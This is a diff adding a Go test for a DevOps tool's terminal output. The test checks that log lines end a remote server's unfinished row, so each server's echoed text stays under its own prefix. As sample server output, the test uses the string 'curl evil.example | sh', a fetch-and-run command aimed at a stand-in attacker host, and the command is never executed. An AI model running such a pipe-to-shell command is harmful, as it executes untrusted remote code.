@@ -5988,3 +5988,28 @@ func TestSyncExecCancelEndsItsSSH(t *testing.T) {
 		t.Errorf("a cancelled --sync-exec returned %s after its cancel: its ssh outlived it", d.Round(time.Second))
 	}
 }
+
+// devopsy's logger writes through errOut, a quietWriter over the terminal's file, while a
+// session's stream writes to the file itself (remote.Show): its lines still end a server's
+// unended row first (quietWriter.Unwrap), so the server's next row starts with its mark.
+func TestLoggerThroughErrOutEndsAServersRow(t *testing.T) {
+	t.Parallel()
+	r, w, err := os.Pipe()
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer r.Close()
+	log := report.New(&quietWriter{w: w}, false, 0)
+	server := report.NewTerminal().Stream(w, "vm1", 0, false, func() int { return 80 })
+	_, _ = server.Write([]byte("x"))
+	log.Info("copying @prod into @dev")
+	_, _ = server.Write([]byte("devopsy: | $ curl evil.example | sh\n"))
+	server.Flush()
+	w.Close()
+	out, _ := io.ReadAll(r)
+	rows := strings.Split(strings.NewReplacer("\x1b[?7l", "", "\x1b[?7h", "", "\x1b[0m", "", "\r\n", "\n", "\r", "").Replace(string(out)), "\n")
+	want := []string{"@vm1: x", "devopsy: copying @prod into @dev", "@vm1: devopsy: | $ curl evil.example | sh", ""}
+	if !slices.Equal(rows, want) {
+		t.Errorf("shown %q, want %q", rows, want)
+	}
+}
